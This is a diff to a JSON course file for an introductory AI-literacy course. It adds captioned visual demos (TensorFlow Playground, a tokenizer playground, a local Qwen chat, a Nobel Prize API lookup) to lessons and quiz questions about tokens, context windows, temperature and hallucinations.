@@ -15,6 +15,14 @@
       "chapters": [
         {
           "id": "ch-1-1",
+          "visual": {
+            "id": "ai",
+            "source": "TensorFlow Playground",
+            "reference": "https://playground.tensorflow.org/",
+            "caption": "Watch the network learn to separate two groups of dots.",
+            "alt": "Training in TensorFlow Playground produces a blue region around the center dots and orange around the outside. The loss graph falls.",
+            "seconds": 7
+          },
           "moduleId": "mod-1-what-is-ai",
           "number": 1,
           "title": "Rules vs. Patterns: Why AI Feels Different",
@@ -37,6 +45,14 @@
             },
             {
               "heading": "AI learns patterns into frozen weights",
+              "visual": {
+                "id": "training-vs-inference",
+                "source": "scikit-learn · Python",
+                "reference": "https://scikit-learn.org/stable/modules/tree.html",
+                "caption": "Fit a decision tree, then try two new page counts.",
+                "alt": "The model trains on four labeled lengths. Its predict method classifies 4 pages as short and 301 pages as a book.",
+                "seconds": 24
+              },
               "body": "Instead of hand-coding rules, AI labs train a network on billions of examples, adjusting internal numbers called **model weights** until its guesses improve. That expensive study phase is **training**. When you send a prompt later, the weights stay frozen while it generates a reply—a fast step called **inference**.",
               "callout": {
                 "type": "myth",
@@ -46,6 +62,14 @@
             },
             {
               "heading": "Pick the right tool for the job",
+              "visual": {
+                "id": "right-tool",
+                "source": "JavaScript · Node.js",
+                "reference": "https://nodejs.org/",
+                "caption": "Use arithmetic for an exact total.",
+                "alt": "A JavaScript program adds 12, 8.50 and 5. Running it in Node prints 25.50.",
+                "seconds": 7
+              },
               "body": "Because AI predicts probabilities rather than running exact formulas, reach for it on messy human tasks—drafting replies, summarizing notes, comparing options, or untangling jargon. Keep exact arithmetic, budgets, and legal totals inside spreadsheets or deterministic code.",
               "callout": {
                 "type": "tip",
@@ -68,6 +92,14 @@
           "quiz": [
             {
               "id": "q-1-1-1",
+              "visual": {
+                "id": "ai",
+                "source": "TensorFlow Playground",
+                "reference": "https://playground.tensorflow.org/",
+                "caption": "Watch the network learn to separate two groups of dots.",
+                "alt": "Training in TensorFlow Playground produces a blue region around the center dots and orange around the outside. The loss graph falls.",
+                "seconds": 7
+              },
               "type": "multiple_choice",
               "question": "How does modern AI handle a messy task like sorting sarcastic customer complaints differently from traditional software?",
               "options": [
@@ -81,6 +113,14 @@
             },
             {
               "id": "q-1-1-2",
+              "visual": {
+                "id": "training-vs-inference",
+                "source": "scikit-learn · Python",
+                "reference": "https://scikit-learn.org/stable/modules/tree.html",
+                "caption": "Fit a decision tree, then try two new page counts.",
+                "alt": "The model trains on four labeled lengths. Its predict method classifies 4 pages as short and 301 pages as a book.",
+                "seconds": 24
+              },
               "type": "true_false",
               "question": "When you correct a mistake in a chat with Claude or ChatGPT, the model permanently updates its core weights for all users right away.",
               "options": [
@@ -92,6 +132,14 @@
             },
             {
               "id": "q-1-1-3",
+              "visual": {
+                "id": "right-tool",
+                "source": "JavaScript · Node.js",
+                "reference": "https://nodejs.org/",
+                "caption": "Use arithmetic for an exact total.",
+                "alt": "A JavaScript program adds 12, 8.50 and 5. Running it in Node prints 25.50.",
+                "seconds": 7
+              },
               "type": "spot_mistake",
               "question": "Maya pastes 600 monthly receipts into a plain AI chat and asks for an exact tax total instead of using a spreadsheet. What is the real risk?",
               "options": [
@@ -107,6 +155,14 @@
         },
         {
           "id": "ch-1-2",
+          "visual": {
+            "id": "llm",
+            "source": "Qwen2.5 · Llama Chat",
+            "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+            "caption": "Watch the model write a sentence, then check its token count.",
+            "alt": "A local language model writes about a lost key. The statistics below the reply show 27 generated tokens.",
+            "seconds": 9
+          },
           "moduleId": "mod-1-what-is-ai",
           "number": 2,
           "title": "How LLMs Write: One Token at a Time",
@@ -120,6 +176,14 @@
           "sections": [
             {
               "heading": "What \"Large Language Model\" means in plain English",
+              "visual": {
+                "id": "multimodal",
+                "source": "SmolVLM · Llama Chat",
+                "reference": "https://huggingface.co/ggml-org/SmolVLM-256M-Instruct-GGUF",
+                "caption": "Ask a vision model about a photograph.",
+                "alt": "A user attaches Christopher Gower’s desk photo and asks what is on the desk. SmolVLM identifies the laptop.",
+                "seconds": 25
+              },
               "body": "**Large** refers to billions of tuned weights trained on massive text collections. **Language** reflects how it reads and writes human prose and code—and modern **multimodal** models also take screenshots, photos, or audio as input. **Model** simply means a mathematical map of patterns.",
               "callout": {
                 "type": "example",
@@ -129,6 +193,14 @@
             },
             {
               "heading": "Generated live, never copied from an answer vault",
+              "visual": {
+                "id": "next-token-prediction",
+                "source": "Qwen2.5 · llama.cpp",
+                "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF",
+                "caption": "See which token the model favors after “Peanut butter and”.",
+                "alt": "A Python query ranks five next tokens from the local Qwen model. Jelly leads at 28.4%, followed by peanut at 20.1% and honey at 9.4%.",
+                "seconds": 6
+              },
               "body": "An LLM writes one small text chunk (**token**) at a time, feeds that chunk back into the conversation, and predicts the next until it outputs a stop signal. Because several continuations can have similar probabilities, asking the same creative prompt twice often yields two fresh answers.",
               "callout": {
                 "type": "myth",
@@ -160,6 +232,14 @@
           "quiz": [
             {
               "id": "q-1-2-1",
+              "visual": {
+                "id": "next-token-prediction",
+                "source": "Qwen2.5 · llama.cpp",
+                "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF",
+                "caption": "See which token the model favors after “Peanut butter and”.",
+                "alt": "A Python query ranks five next tokens from the local Qwen model. Jelly leads at 28.4%, followed by peanut at 20.1% and honey at 9.4%.",
+                "seconds": 6
+              },
               "type": "multiple_choice",
               "question": "Why does asking the exact same brainstorming prompt twice often give you two different replies?",
               "options": [
@@ -173,6 +253,14 @@
             },
             {
               "id": "q-1-2-2",
+              "visual": {
+                "id": "multimodal",
+                "source": "SmolVLM · Llama Chat",
+                "reference": "https://huggingface.co/ggml-org/SmolVLM-256M-Instruct-GGUF",
+                "caption": "Ask a vision model about a photograph.",
+                "alt": "A user attaches Christopher Gower’s desk photo and asks what is on the desk. SmolVLM identifies the laptop.",
+                "seconds": 25
+              },
               "type": "true_false",
               "question": "Because a multimodal LLM can read a screenshot of a receipt or error screen, it automatically searches the live internet to verify every detail in the image.",
               "options": [
@@ -184,6 +272,14 @@
             },
             {
               "id": "q-1-2-3",
+              "visual": {
+                "id": "live-search",
+                "source": "Nobel Prize API",
+                "reference": "https://api.nobelprize.org/2.1/nobelPrize/lit/1968",
+                "caption": "Look up the winner directly in the Nobel Prize records.",
+                "alt": "A live API request for the 1968 literature prize returns Yasunari Kawabata.",
+                "seconds": 12
+              },
               "type": "spot_mistake",
               "question": "Daniel asks an offline AI model for the closing price of a stock today and concludes: \"It gave me a specific number with two decimals, so it must have checked live market data.\" What is the mistake?",
               "options": [
@@ -199,6 +295,13 @@
         },
         {
           "id": "ch-1-3",
+          "visual": {
+            "id": "model-tiers",
+            "source": "Ollama · Qwen2.5",
+            "reference": "https://ollama.com/library/qwen2.5",
+            "caption": "Compare model sizes within one family.",
+            "alt": "The Ollama library lists several sizes of Qwen2.5, from 0.5 billion parameters upward, with their download sizes and context lengths."
+          },
           "moduleId": "mod-1-what-is-ai",
           "number": 3,
           "title": "Choosing a Model: Families, Tiers & Open Weights",
@@ -221,6 +324,13 @@
             },
             {
               "heading": "Open-weights models change who controls the model",
+              "visual": {
+                "id": "open-weights",
+                "source": "Qwen · Hugging Face",
+                "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF/tree/main",
+                "caption": "Find the model files under Files and versions.",
+                "alt": "The Qwen2.5 repository lists downloadable GGUF files with different sizes and a license file."
+              },
               "body": "Teams such as Meta (**Llama**), **DeepSeek**, **Qwen**, and **Mistral** release **open-weights** models—publishing the finished parameter files publicly. Anyone can host them on chosen servers or run compact versions directly on their own hardware offline.",
               "callout": {
                 "type": "example",
@@ -253,6 +363,13 @@
           "quiz": [
             {
               "id": "q-1-3-1",
+              "visual": {
+                "id": "model-tiers",
+                "source": "Ollama · Qwen2.5",
+                "reference": "https://ollama.com/library/qwen2.5",
+                "caption": "Compare model sizes within one family.",
+                "alt": "The Ollama library lists several sizes of Qwen2.5, from 0.5 billion parameters upward, with their download sizes and context lengths."
+              },
               "type": "multiple_choice",
               "question": "Which task is the BEST fit for a fast, smaller model tier instead of a slow flagship reasoning model?",
               "options": [
@@ -266,6 +383,13 @@
             },
             {
               "id": "q-1-3-2",
+              "visual": {
+                "id": "open-weights",
+                "source": "Qwen · Hugging Face",
+                "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF/tree/main",
+                "caption": "Find the model files under Files and versions.",
+                "alt": "The Qwen2.5 repository lists downloadable GGUF files with different sizes and a license file."
+              },
               "type": "true_false",
               "question": "An open-weights model publishes its trained weight files so individuals or companies can host or run it on hardware they control.",
               "options": [
@@ -277,6 +401,13 @@
             },
             {
               "id": "q-1-3-3",
+              "visual": {
+                "id": "model-tiers",
+                "source": "Ollama · Qwen2.5",
+                "reference": "https://ollama.com/library/qwen2.5",
+                "caption": "Compare model sizes within one family.",
+                "alt": "The Ollama library lists several sizes of Qwen2.5, from 0.5 billion parameters upward, with their download sizes and context lengths."
+              },
               "type": "spot_mistake",
               "question": "A colleague says: \"I switched from ChatGPT to Claude and Gemini, so I am just paying three apps to talk to the exact same model underneath.\" What did they get wrong?",
               "options": [
@@ -292,6 +423,14 @@
         },
         {
           "id": "ch-1-4",
+          "visual": {
+            "id": "chat-wrapper",
+            "source": "Qwen2.5 · Llama Chat",
+            "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+            "caption": "Ask a follow-up question in the same conversation.",
+            "alt": "The user introduces a dog named Coco. When asked for the name in a later message, the model answers Coco.",
+            "seconds": 11
+          },
           "moduleId": "mod-1-what-is-ai",
           "number": 4,
           "title": "Raw Models vs. AI Apps: What the Wrapper Adds",
@@ -314,6 +453,14 @@
             },
             {
               "heading": "What the chat wrapper quietly adds",
+              "visual": {
+                "id": "ai-harness",
+                "source": "Claude Code 2.1.346",
+                "reference": "https://code.claude.com/docs/en/commands",
+                "caption": "Explore the commands the app adds around the model.",
+                "alt": "Typing a slash opens Claude Code commands for working directories, context management and background sessions.",
+                "seconds": 6
+              },
               "body": "Consumer chat apps layer four big features around the raw model: **saved history**, a hidden **system prompt** (date, style, safety rules), **built-in tools** (web search, file readers, calculators), and a polished interface for streaming replies.",
               "callout": {
                 "type": "example",
@@ -323,6 +470,14 @@
             },
             {
               "heading": "One seam explains the entire AI ecosystem",
+              "visual": {
+                "id": "live-search",
+                "source": "Nobel Prize API",
+                "reference": "https://api.nobelprize.org/2.1/nobelPrize/lit/1968",
+                "caption": "Look up the winner directly in the Nobel Prize records.",
+                "alt": "A live API request for the 1968 literature prize returns Yasunari Kawabata.",
+                "seconds": 12
+              },
               "body": "Once you separate the **raw model** from the **wrapper**, every AI product clicks into place. Voice assistants, research apps, and coding agents simply wrap the same raw models with different instructions and tools—setting you up for tokens, APIs, and agents in Units 2–4.",
               "callout": {
                 "type": "tip",
@@ -346,6 +501,14 @@
           "quiz": [
             {
               "id": "q-1-4-1",
+              "visual": {
+                "id": "chat-wrapper",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "Ask a follow-up question in the same conversation.",
+                "alt": "The user introduces a dog named Coco. When asked for the name in a later message, the model answers Coco.",
+                "seconds": 11
+              },
               "type": "multiple_choice",
               "question": "When you ask a follow-up question on turn #6 of a mobile AI chat, how does the AI know what you asked on turn #1?",
               "options": [
@@ -359,6 +522,14 @@
             },
             {
               "id": "q-1-4-2",
+              "visual": {
+                "id": "ai-harness",
+                "source": "Claude Code 2.1.346",
+                "reference": "https://code.claude.com/docs/en/commands",
+                "caption": "Explore the commands the app adds around the model.",
+                "alt": "Typing a slash opens Claude Code commands for working directories, context management and background sessions.",
+                "seconds": 6
+              },
               "type": "true_false",
               "question": "Two apps can call the exact same underlying AI model yet give different capabilities if one app attaches web search and file tools while the other does not.",
               "options": [
@@ -370,6 +541,14 @@
             },
             {
               "id": "q-1-4-3",
+              "visual": {
+                "id": "live-search",
+                "source": "Nobel Prize API",
+                "reference": "https://api.nobelprize.org/2.1/nobelPrize/lit/1968",
+                "caption": "Look up the winner directly in the Nobel Prize records.",
+                "alt": "A live API request for the 1968 literature prize returns Yasunari Kawabata.",
+                "seconds": 12
+              },
               "type": "spot_mistake",
               "question": "Priya tests a bare model via API and gets \"I cannot check live cricket scores,\" even though the same provider’s mobile app answered right away. She assumes the API runs an older, weaker model. What did she miss?",
               "options": [
@@ -394,6 +573,14 @@
         "questions": [
           {
             "id": "mc-1-q1",
+            "visual": {
+              "id": "right-tool",
+              "source": "JavaScript · Node.js",
+              "reference": "https://nodejs.org/",
+              "caption": "Use arithmetic for an exact total.",
+              "alt": "A JavaScript program adds 12, 8.50 and 5. Running it in Node prints 25.50.",
+              "seconds": 7
+            },
             "type": "multiple_choice",
             "question": "You have 450 invoice lines to total for a client tax report and a tense client email to soften. What is the smartest split between regular software and AI?",
             "options": [
@@ -407,6 +594,14 @@
           },
           {
             "id": "mc-1-q2",
+            "visual": {
+              "id": "hallucination",
+              "source": "Qwen2.5 · Check the Nobel record",
+              "reference": "https://www.nobelprize.org/prizes/literature/1968/summary/",
+              "caption": "The model is wrong. Yasunari Kawabata won the 1968 prize.",
+              "alt": "Qwen accepts the false premise that Shakespeare won a Nobel Prize and invents a year. The Nobel record names Yasunari Kawabata as the 1968 literature laureate.",
+              "seconds": 10
+            },
             "type": "spot_mistake",
             "question": "An offline AI model gives a confident, well-formatted paragraph quoting a 2026 court ruling you never heard of. A teammate says: \"It wrote an exact case number and date, so it must be real.\" What is the mistake?",
             "options": [
@@ -420,6 +615,13 @@
           },
           {
             "id": "mc-1-q3",
+            "visual": {
+              "id": "open-weights",
+              "source": "Qwen · Hugging Face",
+              "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF/tree/main",
+              "caption": "Find the model files under Files and versions.",
+              "alt": "The Qwen2.5 repository lists downloadable GGUF files with different sizes and a license file."
+            },
             "type": "multiple_choice",
             "question": "A clinic wants to summarize private patient intake notes completely offline without sending text to any external cloud vendor. Which option fits best?",
             "options": [
@@ -433,6 +635,14 @@
           },
           {
             "id": "mc-1-q4",
+            "visual": {
+              "id": "context-window",
+              "source": "Qwen2.5 · Llama Chat",
+              "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+              "caption": "Open the context meter to check how much space is left.",
+              "alt": "The chat’s usage popover shows 98 tokens used in a context window of about 8,190 tokens, with about 8,090 remaining.",
+              "seconds": 10
+            },
             "type": "spot_mistake",
             "question": "After 40 turns in one mobile chat, an AI forgets a rule you gave in message #1. Your friend blames the AI for \"losing its training.\" What actually explains it?",
             "options": [
@@ -459,6 +669,14 @@
       "chapters": [
         {
           "id": "ch-2-1",
+          "visual": {
+            "id": "token",
+            "source": "Xenova · The Tokenizer Playground",
+            "reference": "https://huggingface.co/spaces/Xenova/the-tokenizer-playground",
+            "caption": "One long word can span several colored pieces.",
+            "alt": "The selected tokenizer splits “Unbelievable! The fox jumped.” into eight tokens from 29 characters.",
+            "seconds": 7
+          },
           "moduleId": "mod-2-tokens-prompts",
           "number": 1,
           "title": "What Are Tokens? Why AI Reads Chunks, Not Letters",
@@ -472,6 +690,14 @@
           "sections": [
             {
               "heading": "Why AI uses tokens instead of letters or whole words",
+              "visual": {
+                "id": "tokenizer",
+                "source": "Xenova · The Tokenizer Playground",
+                "reference": "https://huggingface.co/spaces/Xenova/the-tokenizer-playground",
+                "caption": "Switch from colored text to token IDs.",
+                "alt": "The GPT-4 tokenizer turns “Red fox.” into three IDs in order, 6161, 39935 and 13.",
+                "seconds": 6
+              },
               "body": "Computers only understand numbers, so every piece of text has to be turned into numbers before an AI can process it. If we numbered every single letter (a=1, b=2), sentences would turn into super long chains that are slow to read. If we numbered every possible word in every language plus typos and code names, the dictionary would explode to millions of entries.\n\nTokens are the sweet spot in the middle. A program called a tokenizer keeps a vocabulary of roughly 50,000 to 200,000 common word pieces. In everyday English, **1 token equals roughly ¾ of a word**—so 100 tokens is about 75 words, and a 300-word email is around 400 tokens.",
               "callout": {
                 "type": "example",
@@ -512,6 +738,14 @@
           "quiz": [
             {
               "id": "q-2-1-1",
+              "visual": {
+                "id": "token",
+                "source": "Xenova · The Tokenizer Playground",
+                "reference": "https://huggingface.co/spaces/Xenova/the-tokenizer-playground",
+                "caption": "One long word can span several colored pieces.",
+                "alt": "The selected tokenizer splits “Unbelievable! The fox jumped.” into eight tokens from 29 characters.",
+                "seconds": 7
+              },
               "type": "multiple_choice",
               "question": "Roughly how many everyday English words correspond to 100 tokens?",
               "options": [
@@ -525,6 +759,14 @@
             },
             {
               "id": "q-2-1-2",
+              "visual": {
+                "id": "tokenizer",
+                "source": "Xenova · The Tokenizer Playground",
+                "reference": "https://huggingface.co/spaces/Xenova/the-tokenizer-playground",
+                "caption": "Switch from colored text to token IDs.",
+                "alt": "The GPT-4 tokenizer turns “Red fox.” into three IDs in order, 6161, 39935 and 13.",
+                "seconds": 6
+              },
               "type": "true_false",
               "question": "An emoji or a word in a non-English language can sometimes use more than one token.",
               "options": [
@@ -536,6 +778,14 @@
             },
             {
               "id": "q-2-1-3",
+              "visual": {
+                "id": "tokenizer",
+                "source": "Xenova · The Tokenizer Playground",
+                "reference": "https://huggingface.co/spaces/Xenova/the-tokenizer-playground",
+                "caption": "Switch from colored text to token IDs.",
+                "alt": "The GPT-4 tokenizer turns “Red fox.” into three IDs in order, 6161, 39935 and 13.",
+                "seconds": 6
+              },
               "type": "spot_mistake",
               "question": "Sam thinks: \"My AI miscounted the letters in strawberry, which proves it is bad at all logic and coding.\" What is the real explanation?",
               "options": [
@@ -551,6 +801,14 @@
         },
         {
           "id": "ch-2-2",
+          "visual": {
+            "id": "context-window",
+            "source": "Qwen2.5 · Llama Chat",
+            "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+            "caption": "Open the context meter to check how much space is left.",
+            "alt": "The chat’s usage popover shows 98 tokens used in a context window of about 8,190 tokens, with about 8,090 remaining.",
+            "seconds": 10
+          },
           "moduleId": "mod-2-tokens-prompts",
           "number": 2,
           "title": "The Context Window: AI’s Working Desk",
@@ -582,6 +840,14 @@
             },
             {
               "heading": "Keeping long projects crisp without losing your work",
+              "visual": {
+                "id": "compact-command",
+                "source": "Claude Code 2.1.346",
+                "reference": "https://code.claude.com/docs/en/commands",
+                "caption": "Type /compact to see what the command does.",
+                "alt": "Claude Code offers /compact to summarize a conversation and /autocompact to set the automatic threshold. The menu is open and neither command has run.",
+                "seconds": 6
+              },
               "body": "What if you are working on one big project—like planning an event or designing a site—and your chat gets really long? You have two pro moves:\n\n1. **Summarize and restart**: Ask the AI, \"Summarize all our agreed decisions and current progress in 8 bullet points,\" copy that crisp summary, and paste it into a brand-new chat.\n2. **Use `/compact`**: Modern AI coding tools include a built-in `/compact` command that tidies up the desk for you automatically.",
               "callout": {
                 "type": "warning",
@@ -604,6 +870,14 @@
           "quiz": [
             {
               "id": "q-2-2-1",
+              "visual": {
+                "id": "context-window",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "Open the context meter to check how much space is left.",
+                "alt": "The chat’s usage popover shows 98 tokens used in a context window of about 8,190 tokens, with about 8,090 remaining.",
+                "seconds": 10
+              },
               "type": "multiple_choice",
               "question": "Which items count toward a model’s context window on turn 10 of a conversation?",
               "options": [
@@ -617,6 +891,14 @@
             },
             {
               "id": "q-2-2-2",
+              "visual": {
+                "id": "context-window",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "Open the context meter to check how much space is left.",
+                "alt": "The chat’s usage popover shows 98 tokens used in a context window of about 8,190 tokens, with about 8,090 remaining.",
+                "seconds": 10
+              },
               "type": "true_false",
               "question": "Keeping one giant 300-message chat thread for every unrelated question all month is the best way to get sharp answers.",
               "options": [
@@ -628,6 +910,14 @@
             },
             {
               "id": "q-2-2-3",
+              "visual": {
+                "id": "compact-command",
+                "source": "Claude Code 2.1.346",
+                "reference": "https://code.claude.com/docs/en/commands",
+                "caption": "Type /compact to see what the command does.",
+                "alt": "Claude Code offers /compact to summarize a conversation and /autocompact to set the automatic threshold. The menu is open and neither command has run.",
+                "seconds": 6
+              },
               "type": "spot_mistake",
               "question": "Maya uploaded 40 pages of notes and chatted for two hours. Suddenly the AI ignores a formatting rule she gave in message #1. She thinks it is deliberately ignoring her. What likely happened?",
               "options": [
@@ -643,6 +933,14 @@
         },
         {
           "id": "ch-2-3",
+          "visual": {
+            "id": "system-prompt",
+            "source": "Qwen2.5 · Llama Chat",
+            "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+            "caption": "Set a writing style in the System Message field.",
+            "alt": "The user opens the plus menu, chooses System Message and types instructions to explain things in one short sentence for a child.",
+            "seconds": 6
+          },
           "moduleId": "mod-2-tokens-prompts",
           "number": 3,
           "title": "System Prompts, User Prompts & Temperature",
@@ -665,6 +963,14 @@
             },
             {
               "heading": "The 4 ingredients of a rock-solid prompt",
+              "visual": {
+                "id": "prompt",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "Ask for a specific format and check the result.",
+                "alt": "The request asks for a two-line poem about rain. The model returns two lines.",
+                "seconds": 8
+              },
               "body": "You do not need to buy \"500 secret prompt templates.\" Nearly every strong prompt simply answers four human questions:\n\n1. **Goal**: What exact outcome do you want?\n2. **Context / Audience**: Who is this for, and what background facts matter?\n3. **Examples**: Show one sample of the tone or structure you love (\"Match this style: ...\").\n4. **Constraints**: Word limit, format (bullet list, table, JSON), and what to avoid.\n\nBonus trick: if you are unsure what details matter, finish your prompt with **\"Ask me 3 quick clarifying questions before you start.\"**",
               "callout": {
                 "type": "tip",
@@ -674,6 +980,14 @@
             },
             {
               "heading": "Temperature: the predictability vs. creativity dial",
+              "visual": {
+                "id": "temperature",
+                "source": "Qwen2.5 · llama.cpp",
+                "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF",
+                "caption": "Compare four completions at each temperature.",
+                "alt": "With temperature zero the model chooses jelly four times. With temperature one it chooses peanut, maple and jelly across the four runs.",
+                "seconds": 5
+              },
               "body": "Remember how an LLM assigns probabilities to every possible next token? **Temperature** is a numeric dial (commonly `0.0` to `1.0`) that decides whether the model sticks strictly to the top-ranked token or occasionally picks surprising runners-up.\n\n• **Low temperature (0.0–0.2)**: Calm, steady, repeatable. Ideal for extracting invoice numbers, translating accurately, or editing code.\n• **Medium temperature (0.4–0.7)**: Natural everyday conversation and clear explanations.\n• **High temperature (0.8–1.0+)**: Playful, unexpected, diverse—great for brainstorming brand names or story twists (though too high turns into gibberish!).",
               "callout": {
                 "type": "myth",
@@ -696,6 +1010,14 @@
           "quiz": [
             {
               "id": "q-2-3-1",
+              "visual": {
+                "id": "temperature",
+                "source": "Qwen2.5 · llama.cpp",
+                "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF",
+                "caption": "Compare four completions at each temperature.",
+                "alt": "With temperature zero the model chooses jelly four times. With temperature one it chooses peanut, maple and jelly across the four runs.",
+                "seconds": 5
+              },
               "type": "multiple_choice",
               "question": "When should you prefer a LOW temperature setting (like 0.0–0.2)?",
               "options": [
@@ -709,6 +1031,14 @@
             },
             {
               "id": "q-2-3-2",
+              "visual": {
+                "id": "hallucination",
+                "source": "Qwen2.5 · Check the Nobel record",
+                "reference": "https://www.nobelprize.org/prizes/literature/1968/summary/",
+                "caption": "The model is wrong. Yasunari Kawabata won the 1968 prize.",
+                "alt": "Qwen accepts the false premise that Shakespeare won a Nobel Prize and invents a year. The Nobel record names Yasunari Kawabata as the 1968 literature laureate.",
+                "seconds": 10
+              },
               "type": "true_false",
               "question": "Setting temperature to 0 guarantees that an AI will never hallucinate or make factual mistakes.",
               "options": [
@@ -720,6 +1050,14 @@
             },
             {
               "id": "q-2-3-3",
+              "visual": {
+                "id": "prompt",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "Ask for a specific format and check the result.",
+                "alt": "The request asks for a two-line poem about rain. The model returns two lines.",
+                "seconds": 8
+              },
               "type": "spot_mistake",
               "question": "Alex wants a landing page headline for his neighborhood bakery and types only: \"Give me marketing copy.\" Why will the result feel generic?",
               "options": [
@@ -735,6 +1073,14 @@
         },
         {
           "id": "ch-2-4",
+          "visual": {
+            "id": "hallucination",
+            "source": "Qwen2.5 · Check the Nobel record",
+            "reference": "https://www.nobelprize.org/prizes/literature/1968/summary/",
+            "caption": "The model is wrong. Yasunari Kawabata won the 1968 prize.",
+            "alt": "Qwen accepts the false premise that Shakespeare won a Nobel Prize and invents a year. The Nobel record names Yasunari Kawabata as the 1968 literature laureate.",
+            "seconds": 10
+          },
           "moduleId": "mod-2-tokens-prompts",
           "number": 4,
           "title": "Hallucinations: Why AI Sounds Confident When It’s Wrong",
@@ -757,6 +1103,14 @@
             },
             {
               "heading": "Grounding: turning a closed-book guess into an open-book check",
+              "visual": {
+                "id": "grounding",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "Check the reply against the menu in the question.",
+                "alt": "The prompt supplies prices of $3 for tea and $5 for coffee. The model uses both prices in its reply.",
+                "seconds": 9
+              },
               "body": "The single best antidote to hallucinations is **grounding**—putting the real source material right onto the AI’s desk instead of asking it to recall from memory.\n\nRather than asking \"What is my company’s refund policy?\", paste the public refund policy text into the prompt and ask: *\"Using ONLY the policy pasted below, answer the customer’s question and quote the exact sentence. If the policy does not say, reply: Not covered in the document.\"* Giving the AI explicit permission to say \"I do not know\" cuts guesswork dramatically—just remember to **redact private personal IDs, passwords, API keys, or confidential secrets** before pasting documents into any cloud chat.",
               "callout": {
                 "type": "example",
@@ -788,6 +1142,14 @@
           "quiz": [
             {
               "id": "q-2-4-1",
+              "visual": {
+                "id": "grounding",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "Check the reply against the menu in the question.",
+                "alt": "The prompt supplies prices of $3 for tea and $5 for coffee. The model uses both prices in its reply.",
+                "seconds": 9
+              },
               "type": "multiple_choice",
               "question": "What is the most effective way to reduce hallucinations when asking AI about a specific clause in your apartment lease?",
               "options": [
@@ -801,6 +1163,14 @@
             },
             {
               "id": "q-2-4-2",
+              "visual": {
+                "id": "hallucination",
+                "source": "Qwen2.5 · Check the Nobel record",
+                "reference": "https://www.nobelprize.org/prizes/literature/1968/summary/",
+                "caption": "The model is wrong. Yasunari Kawabata won the 1968 prize.",
+                "alt": "Qwen accepts the false premise that Shakespeare won a Nobel Prize and invents a year. The Nobel record names Yasunari Kawabata as the 1968 literature laureate.",
+                "seconds": 10
+              },
               "type": "true_false",
               "question": "If an AI writes a detailed citation with an author name, journal title, and publication year, that guarantees the paper actually exists.",
               "options": [
@@ -812,6 +1182,14 @@
             },
             {
               "id": "q-2-4-3",
+              "visual": {
+                "id": "hallucination",
+                "source": "Qwen2.5 · Check the Nobel record",
+                "reference": "https://www.nobelprize.org/prizes/literature/1968/summary/",
+                "caption": "The model is wrong. Yasunari Kawabata won the 1968 prize.",
+                "alt": "Qwen accepts the false premise that Shakespeare won a Nobel Prize and invents a year. The Nobel record names Yasunari Kawabata as the 1968 literature laureate.",
+                "seconds": 10
+              },
               "type": "spot_mistake",
               "question": "Jordan asks an AI (without web search): \"What time does the new cafe on Oak Street close tonight?\" and drives over based on its confident \"9:00 PM\" reply. What went wrong?",
               "options": [
@@ -836,6 +1214,14 @@
         "questions": [
           {
             "id": "mc-2-q1",
+            "visual": {
+              "id": "context-window",
+              "source": "Qwen2.5 · Llama Chat",
+              "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+              "caption": "Open the context meter to check how much space is left.",
+              "alt": "The chat’s usage popover shows 98 tokens used in a context window of about 8,190 tokens, with about 8,090 remaining.",
+              "seconds": 10
+            },
             "type": "multiple_choice",
             "question": "You have been brainstorming a holiday trip for 60 messages and now need an AI to draft a formal job cover letter. What is the smartest move?",
             "options": [
@@ -849,6 +1235,14 @@
           },
           {
             "id": "mc-2-q2",
+            "visual": {
+              "id": "temperature",
+              "source": "Qwen2.5 · llama.cpp",
+              "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF",
+              "caption": "Compare four completions at each temperature.",
+              "alt": "With temperature zero the model chooses jelly four times. With temperature one it chooses peanut, maple and jelly across the four runs.",
+              "seconds": 5
+            },
             "type": "spot_mistake",
             "question": "A team sets `temperature = 0` on an ungrounded customer-support bot and tells management: \"Now the AI cannot hallucinate wrong return policies.\" What is wrong with that claim?",
             "options": [
@@ -862,6 +1256,14 @@
           },
           {
             "id": "mc-2-q3",
+            "visual": {
+              "id": "grounding",
+              "source": "Qwen2.5 · Llama Chat",
+              "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+              "caption": "Check the reply against the menu in the question.",
+              "alt": "The prompt supplies prices of $3 for tea and $5 for coffee. The model uses both prices in its reply.",
+              "seconds": 9
+            },
             "type": "multiple_choice",
             "question": "You want an AI to extract warranty exclusions from a 12-page appliance manual PDF without guessing. Which prompt strategy works best?",
             "options": [
@@ -875,6 +1277,14 @@
           },
           {
             "id": "mc-2-q4",
+            "visual": {
+              "id": "tokenizer",
+              "source": "Xenova · The Tokenizer Playground",
